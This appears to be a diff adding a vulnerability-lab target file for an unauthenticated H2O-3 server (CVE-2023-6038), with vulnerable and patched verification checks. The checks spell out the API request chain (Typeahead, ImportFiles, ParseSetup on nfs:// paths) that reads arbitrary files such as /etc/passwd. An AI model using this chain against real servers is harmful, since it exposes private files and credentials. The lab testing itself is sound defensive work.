@@ -1,0 +1,130 @@
+apiVersion: vulnsuite/v1
+kind: Target
+
+metadata:
+  id: h2o-3-unauthenticated-access
+  summary: >-
+    H2O-3 (the h2oai machine learning server) started the way it ships, with
+    no login option: the Flow UI and the whole REST API on port 54321 answer
+    any network client. /3/Typeahead/files lists server directories,
+    /3/ImportFiles registers any local path as a frame key and /3/ParseSetup
+    returns the content of that file in its preview, so an anonymous client
+    reads every file the H2O user can read (CWE-306, CWE-862). The patched
+    state runs the same release with -hash_login and a realm file, so every
+    request without the HTTP Basic credential is answered with 401. Verified
+    benignly by reading a planted token file and /etc/passwd and deleting the
+    two frame keys again; nothing is written.
+  vuln_refs: [VS-MISCONF-H2O-NOAUTH, CVE-2023-6038]
+  cwe: [CWE-306, CWE-862]
+  severity: high
+  class: [misconfig]
+  tags: [h2o, h2o-3, machine-learning, java, unauth, file-read, lfi, misconfiguration, config-axis]
+  disclosed: "2023-11-16"
+  references:
+    - https://docs.h2o.ai/h2o/latest-stable/h2o-docs/starting-h2o.html
+    - https://docs.h2o.ai/h2o/latest-stable/h2o-docs/security.html
+    - https://huntr.com/bounties/380fce33-fec5-49d9-a101-12c972125d8c
+    - https://nvd.nist.gov/vuln/detail/CVE-2023-6038
+    - https://github.com/h2oai/h2o-3/issues/15972
+    - https://cwe.mitre.org/data/definitions/306.html
+  maintainer: ruzfi
+  added: "2026-12-25"
+  fidelity: real
+  detection: scanner
+  detected_by: ["nuclei:CVE-2023-6038", "nuclei:h2o-arbitary-file-read", "nuclei:h2o-dashboard"]
+  verified_on:
+    date: "2026-12-25"
+    vulnsuite: v0.9.4
+    host: linux/arm64
+    states: [vulnerable, patched]
+
+base:
+  kind: build
+  context: src
+  dockerfile: Dockerfile
+
+requires:
+  arch: [amd64, arm64]
+
+service:
+  ports:
+    - { container: 54321, protocol: http }
+  healthcheck:
+    tcp: { port: 54321 }
+    timeout: 120s
+
+states:
+  vulnerable:
+    verify:
+      - exec:
+          run: /usr/local/bin/vs-h2o-probe
+          expect_exit: 0
+          timeout: 180
+          stdout_matches: '^client: anonymous\ntarget: non-loopback yes\ncloud: 200 version=3\.44\.0\.3\ntypeahead: 200 lists /home/h2o/vs-service-token\ntoken-import: 200 key=nfs://home/h2o/vs-service-token\ntoken-parse: 200 content=vs-h2o-token-5e1f9c3a7b2d4860\npasswd-import: 200 key=nfs://etc/passwd\npasswd-parse: 200 content=root:x:0:0:root:/root:/bin/bash\ncleanup: no frame key left\n$'
+      - http:
+          method: GET
+          path: /3/Cloud
+          status: 200
+          header_absent: [WWW-Authenticate]
+          header_matches: { Content-Type: "application/json" }
+          body_matches: '"version":"3\.44\.0\.3"[\s\S]*"cloud_size":1'
+      - http:
+          method: GET
+          path: "/3/Typeahead/files?src=%2Fhome%2Fh2o%2F&limit=50"
+          status: 200
+          header_absent: [WWW-Authenticate]
+          body_matches: '"matches":\[[^\]]*"/home/h2o/vs-service-token"'
+  patched:
+    command: ["java", "-Xmx1g", "-jar", "/opt/h2o/h2o.jar", "-port", "54321", "-name", "vs-h2o", "-flatfile", "/opt/h2o/conf/flatfile.txt", "-hash_login", "-login_conf", "/opt/h2o/conf/realm.properties"]
+    overlay:
+      - { src: files/patched/realm.properties, dest: conf/realm.properties }
+    verify:
+      - exec:
+          run: /usr/local/bin/vs-h2o-probe
+          expect_exit: 0
+          timeout: 180
+          stdout_matches: '^client: anonymous\ntarget: non-loopback yes\ncloud: 401 basic realm="H2O"\n$'
+      - exec:
+          run: /usr/local/bin/vs-h2o-probe --user vsanalyst --password Vs-H2o-7c2e91b4a6d0
+          expect_exit: 0
+          timeout: 180
+          stdout_matches: '^client: vsanalyst\ntarget: non-loopback yes\ncloud: 200 version=3\.44\.0\.3\ntypeahead: 200 lists /home/h2o/vs-service-token\ntoken-import: 200 key=nfs://home/h2o/vs-service-token\ntoken-parse: 200 content=vs-h2o-token-5e1f9c3a7b2d4860\npasswd-import: 200 key=nfs://etc/passwd\npasswd-parse: 200 content=root:x:0:0:root:/root:/bin/bash\ncleanup: no frame key left\n$'
+      - http:
+          method: GET
+          path: /3/Cloud
+          status: 401
+          header_matches: { WWW-Authenticate: '^basic realm="H2O"' }
+          body_absent: '"version"'
+      - http:
+          method: GET
+          path: "/3/Typeahead/files?src=%2Fhome%2Fh2o%2F&limit=50"
+          status: 401
+          header_matches: { WWW-Authenticate: '^basic realm="H2O"' }
+          body_absent: 'vs-service-token'
+      - http:
+          method: GET
+          path: "/3/ImportFiles?path=%2Fhome%2Fh2o%2Fvs-service-token"
+          status: 401
+          header_matches: { WWW-Authenticate: '^basic realm="H2O"' }
+          body_absent: 'destination_frames'
+      - http:
+          method: POST
+          path: /3/ParseSetup
+          headers: { Content-Type: "application/x-www-form-urlencoded" }
+          body: 'source_frames=%5B%22nfs%3A%2F%2Fhome%2Fh2o%2Fvs-service-token%22%5D'
+          status: 401
+          header_matches: { WWW-Authenticate: '^basic realm="H2O"' }
+          body_absent: 'vs-h2o-token'
+      - http:
+          method: GET
+          path: /3/Cloud
+          headers: { Authorization: "Basic dnNhbmFseXN0OnZzLXdyb25n" }
+          status: 401
+          header_matches: { WWW-Authenticate: '^basic realm="H2O"' }
+          body_absent: '"version"'
+      - http:
+          method: GET
+          path: /3/Cloud
+          headers: { Authorization: "Basic dnNhbmFseXN0OlZzLUgyby03YzJlOTFiNGE2ZDA=" }
+          status: 200
+          body_matches: '"version":"3\.44\.0\.3"[\s\S]*"cloud_size":1'
